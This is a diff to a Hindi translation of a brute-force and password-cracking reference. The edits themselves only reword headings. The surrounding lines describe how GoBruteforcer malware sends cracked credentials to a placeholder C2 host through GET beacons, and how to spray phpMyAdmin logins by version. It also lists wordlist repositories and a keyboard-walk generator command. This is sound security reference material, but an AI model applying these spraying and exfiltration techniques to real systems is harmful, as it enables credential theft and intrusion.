@@ -82,7 +82,7 @@ Finished in 0.920s.
 
 ### [pydictor](https://github.com/LandGrey/pydictor)
 
-### <span class="translation-source-anchor" id="wordlists"></span>शब्द-सूचियाँ
+### <span class="translation-source-anchor" id="wordlists"></span>वर्डलिस्ट
 
 - [**https://github.com/danielmiessler/SecLists**](https://github.com/danielmiessler/SecLists)
 - [**https://github.com/Dormidera/WordList-Compendium**](https://github.com/Dormidera/WordList-Compendium)
@@ -105,7 +105,7 @@ GoBruteforcer मैलवेयर के स्कैनिंग कार्
 - **मिले हुए परिणामों को बाहर भेजें** , जैसे `http://<c2>:9090/pst?i=<ip>&c=<svc_code>&u=<user>&p=<pass>&e=<extra>` जैसे छोटे HTTP GET बीकनों के ज़रिए (सेवा कोड: `1=PMA`, `2=MySQL`, `3=FTP`, `4=Postgres`), और सामान्य ब्राउज़र User-Agent का दोबारा इस्तेमाल करके सामान्य ट्रैफ़िक में घुल-मिल जाएँ।
 - **phpMyAdmin स्प्रे** में `GET /index.php?lang=en` के ज़रिए लगभग 80 संभावित पथों पर ब्रूट-फोर्स किया जा सकता है। PMA संकेतकों (`pmahomme` थीम/`phpmyadmin.css`/`navigation.php`) का पता लगाएँ और प्रमाणीकरण का तरीका तय करने के लिए `codemirror.css?v=X.Y.Z` पार्स करें: `<4.9` से पुराने संस्करण GET पैरामीटर `pma_username`/`pma_password` स्वीकार करते हैं; `>=4.9` से नए संस्करण `server=1`, CSRF `token` और उन्हीं क्रेडेंशियल्स के साथ POST का इस्तेमाल करते हैं।
 
-## <span class="translation-source-anchor" id="services"></span>सर्विस
+## <span class="translation-source-anchor" id="services"></span>सेवाएँ
 
 सेवा के नाम के वर्णक्रमानुसार क्रमबद्ध।
 
@@ -782,7 +782,7 @@ hash-identifier
 
 ### <span class="translation-source-anchor" id="wordlist-generation-tools"></span>**वर्डलिस्ट बनाने के टूल**
 
-- [**kwprocessor**](https://github.com/hashcat/kwprocessor)**:** कॉन्फ़िगर किए जा सकने वाले बेस अक्षरों, कीमैप और रूट के साथ उन्नत कीबोर्ड-वॉक जनरेटर।
+- [**kwprocessor**](https://github.com/hashcat/kwprocessor): कॉन्फ़िगर करने योग्य आधार वर्णों, कीमैप और मार्गों वाला उन्नत कीबोर्ड-वॉक जनरेटर।
 
 ```bash
 kwp64.exe basechars\custom.base keymaps\uk.keymap routes\2-to-10-max-3-direction-changes.route -o D:\Tools\keywalk.txt
